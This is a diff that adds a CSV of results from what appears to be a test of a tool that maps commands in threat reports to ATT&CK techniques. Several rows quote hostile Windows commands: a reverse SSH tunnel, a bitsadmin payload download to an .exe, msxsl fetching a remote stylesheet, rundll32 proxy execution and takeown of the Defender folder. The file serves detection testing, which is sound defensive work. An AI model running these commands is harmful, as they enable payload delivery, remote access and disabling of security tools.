@@ -1,0 +1,11 @@
+report,technique,expected,found,method,command,command_hit
+h01_sniffing.txt,T1040,yes,True,program,"""C:\Program Files\Wireshark\tshark.exe"" -i 3 -w C:\Users\Public\c.pcapng",True
+h01_sniffing.txt,T1113,yes,True,program,C:\Windows\System32\psr.exe /start /gui 0 /output C:\Users\Public\s.zip,True
+h02_benign_mentions.txt,T1105,no,True,program,certutil -hashfile setup.exe SHA256,
+h02_benign_mentions.txt,T1615,no,True,program,gpresult /r,
+h03_tunnel.html,T1572,yes,True,program,ssh.exe -N -R 13389:127.0.0.1:3389 tunnel@192.0.2.44 Later the host,True
+h03_tunnel.html,T1529,yes,True,program,shutdown /r /f /t 0,True
+h04_proxy_exec.txt,T1218.011,yes,True,program,"rundll32.exe C:\Users\victim\AppData\Local\Temp\kbd.sys,DllMain",True
+h04_proxy_exec.txt,T1220,yes,True,program,msxsl.exe C:\Users\Public\cfg.xml https://static.cdn-update.com/t.xsl,True
+h05_bits_takeown.txt,T1197,yes,True,program,bitsadmin /transfer upd /priority foreground http://192.0.2.80/u.dat C:\Users\Public\u.exe,True
+h05_bits_takeown.txt,T1222.001,yes,True,program,"takeown /f ""C:\ProgramData\Microsoft\Windows Defender"" /r /d y",True
